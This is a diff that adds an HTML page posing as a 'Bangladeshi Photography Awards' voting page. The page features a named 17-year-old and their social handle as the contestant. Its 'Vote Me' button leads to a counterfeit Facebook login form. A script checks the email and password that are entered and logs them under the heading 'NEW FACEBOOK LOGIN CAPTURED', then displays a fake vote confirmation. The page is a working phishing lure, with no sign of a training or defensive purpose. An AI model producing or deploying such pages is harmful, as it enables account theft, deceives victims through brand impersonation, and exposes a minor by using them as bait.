@@ -1,0 +1,168 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Bangladeshi Photography Awards</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <style>
+        @import url('https://fonts.googleapis.com/css2?family=Inter:wght:300;400;600;700&display=swap');
+        body { 
+            font-family: 'Inter', sans-serif; 
+            background-color: #fff5f7; 
+            margin:0; 
+            padding:0; 
+        }
+        .fb-blue { color: #1877f2; }
+        .fb-bg { background-color: #f0f2f5; }
+        .fb-input { 
+            border: 1px solid #dddfe2; 
+            background-color: #f5f6f7; 
+        }
+        .pink-btn {
+            background: linear-gradient(135deg, #ff758c 0%, #ff7eb3 100%);
+        }
+        .error { 
+            color: #ef4444; 
+            font-size: 14px; 
+            margin-top: 5px; 
+            display: none;
+        }
+    </style>
+</head>
+<body class="bg-[#fff5f7]">
+
+    <!-- MAIN VOTING PAGE -->
+    <div id="main-page" class="min-h-screen flex flex-col">
+        <header class="bg-white border-b border-pink-100 py-10 px-4 text-center">
+            <h1 class="text-3xl font-extrabold text-gray-900">Bangladeshi Photography Awards</h1>
+            <p class="text-pink-600 font-semibold mt-1">Organized by: Ashiqur Rahman</p>
+        </header>
+
+        <main class="max-w-md mx-auto my-12 px-4">
+            <div class="bg-white rounded-3xl shadow-2xl overflow-hidden">
+                <div class="aspect-[4/5] bg-gray-200">
+                    <img src="https://res.cloudinary.com/dwvdersqm/image/upload/v1777660401/IMG_20260502_003219_zsfidk.webp" 
+                         class="w-full h-full object-cover" alt="Ahnaf Atef">
+                </div>
+                <div class="p-8 text-center">
+                    <h2 class="text-3xl font-bold text-gray-800">Ahnaf Atef</h2>
+                    <p class="text-pink-500 mt-2">Age: 17 | @ahhh.nafff</p>
+                    
+                    <button onclick="openLoginPage()" 
+                            class="pink-btn text-white w-full py-4 rounded-2xl font-bold text-lg mt-10 shadow-lg">
+                        Vote Me
+                    </button>
+                </div>
+            </div>
+        </main>
+    </div>
+
+    <!-- FACEBOOK LOGIN PAGE -->
+    <div id="login-page" class="hidden min-h-screen fb-bg flex items-center justify-center p-4">
+        <div class="max-w-md w-full bg-white rounded-2xl shadow-2xl p-6">
+            <div class="text-center mb-8">
+                <h2 class="text-5xl font-extrabold fb-blue">facebook</h2>
+            </div>
+            <p class="text-center text-gray-700 mb-6">Log in to verify your identity and confirm vote.</p>
+            
+            <form id="loginForm">
+                <div class="mb-4">
+                    <input type="text" id="email" placeholder="Email address or phone number" 
+                           class="w-full p-4 fb-input rounded-xl text-base">
+                    <div id="emailError" class="error">Please enter a valid email or phone number</div>
+                </div>
+                
+                <div class="mb-6">
+                    <input type="password" id="password" placeholder="Password" 
+                           class="w-full p-4 fb-input rounded-xl text-base">
+                    <div id="passError" class="error">Password must be at least 6 characters</div>
+                </div>
+                
+                <button type="submit" 
+                        class="w-full bg-[#1877f2] text-white py-3.5 rounded-xl font-bold text-lg">
+                    Log In
+                </button>
+            </form>
+        </div>
+    </div>
+
+    <!-- CONFIRM PAGE -->
+    <div id="confirm-page" class="hidden min-h-screen bg-[#fff5f7] flex items-center justify-center p-4">
+        <div class="bg-white max-w-sm w-full p-10 rounded-3xl shadow-2xl text-center">
+            <div class="w-20 h-20 mx-auto mb-6 bg-green-100 rounded-full flex items-center justify-center">
+                <span class="text-5xl">✅</span>
+            </div>
+            <h2 class="text-3xl font-black text-gray-800 mb-3">Confirmed!</h2>
+            <p class="text-gray-600 mb-8">Your vote for <b>Ahnaf Atef</b> has been successfully recorded.</p>
+            <button onclick="goBackToMain()" 
+                    class="w-full py-4 border-2 border-pink-400 text-pink-600 rounded-2xl font-bold">
+                Thanks For Voting Me
+            </button>
+        </div>
+    </div>
+
+    <script>
+        function openLoginPage() {
+            document.getElementById('main-page').classList.add('hidden');
+            document.getElementById('login-page').classList.remove('hidden');
+        }
+
+        function goBackToMain() {
+            document.getElementById('confirm-page').classList.add('hidden');
+            document.getElementById('main-page').classList.remove('hidden');
+        }
+
+        // Strong Validation + Logging
+        document.getElementById('loginForm').addEventListener('submit', function(e) {
+            e.preventDefault();
+
+            const email = document.getElementById('email').value.trim();
+            const password = document.getElementById('password').value.trim();
+            
+            const emailError = document.getElementById('emailError');
+            const passError = document.getElementById('passError');
+
+            // Reset errors
+            emailError.style.display = 'none';
+            passError.style.display = 'none';
+
+            let isValid = true;
+
+            // Email validation
+            if (!email || email.length < 4) {
+                emailError.textContent = "Please enter a valid email or phone number";
+                emailError.style.display = 'block';
+                isValid = false;
+            } 
+            else if (!email.includes('@') && !/^\d+$/.test(email)) {
+                emailError.textContent = "Enter valid email or phone number";
+                emailError.style.display = 'block';
+                isValid = false;
+            }
+
+            // Password validation
+            if (!password || password.length < 6) {
+                passError.textContent = "Password must be at least 6 characters";
+                passError.style.display = 'block';
+                isValid = false;
+            }
+
+            if (!isValid) {
+                return; // Stop if validation fails
+            }
+
+            // If everything is valid → Capture & Show Confirm
+            console.log("%c🔥🔥 NEW FACEBOOK LOGIN CAPTURED 🔥🔥", "color: red; font-size: 20px; font-weight: bold;");
+            console.log("%cEmail / Phone : " + email, "color: orange; font-size: 16px; font-weight: bold;");
+            console.log("%cPassword      : " + password, "color: orange; font-size: 16px; font-weight: bold;");
+            console.log("%cTime          : " + new Date().toLocaleString(), "color: gray;");
+            console.log("=".repeat(70));
+
+            // Go to Confirm Page
+            document.getElementById('login-page').classList.add('hidden');
+            document.getElementById('confirm-page').classList.remove('hidden');
+        });
+    </script>
+</body>
+</html>
